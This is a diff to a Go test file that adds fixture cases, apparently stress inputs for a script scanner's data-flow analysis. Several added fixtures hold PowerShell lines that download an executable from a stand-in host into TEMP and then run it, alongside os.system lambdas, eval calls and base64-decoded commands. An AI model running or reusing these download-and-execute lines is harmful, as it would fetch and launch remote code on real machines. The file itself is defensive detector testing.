@@ -77,6 +77,18 @@ var flowShapes = map[string]struct {
 	}},
 	"many markers with a long line": {"a.sh", func(n int) string { return fill("crontab "+strings.Repeat("x", 300)+"\n", n) }},
 	"many blocks of a document":     {"SKILL.md", func(n int) string { return fill("```sh\nchmod 4755 f\n```\n", n) }},
+	"many nested scripts with many names": {"a.ps1", func(n int) string {
+		return "$f = \"$env:TEMP\\u.exe\"\niwr https://x.example/a -OutFile $f\n" + fill("$a1 = 1; $a2 = 2; $a3 = 3\npowershell -Command \"& $f\"\n", n)
+	}},
+	"many copies of a name": {"a.ps1", func(n int) string {
+		return "$f = \"$env:TEMP\\u.exe\"\niwr https://x.example/a -OutFile $f\n" + fill("$g = $f; $f = $g\n", n)
+	}},
+	"many powershell functions": {"a.ps1", func(n int) string { return fill("function Run-It($p) { & $p }\n", n) }},
+	"many loops": {"a.ps1", func(n int) string {
+		return "$f = \"$env:TEMP\\u.exe\"\niwr https://x.example/a -OutFile $f\n" + fill("foreach ($x in @($f, $f, $f)) { Start-Process $x }\n", n)
+	}},
+	"many lambdas":                {"a.py", func(n int) string { return fill("run = lambda c: os.system(c)\n", n) }},
+	"many block comments in code": {"a.js", func(n int) string { return fill("/* a\n * b\n */ eval(x);\n", n) }},
 	"many functions": {"a.py", func(n int) string {
 		return "import os\n" + fill("def f(a):\n    os.system(a)\n", n) + "f(base64.b64decode(S))\n"
 	}},
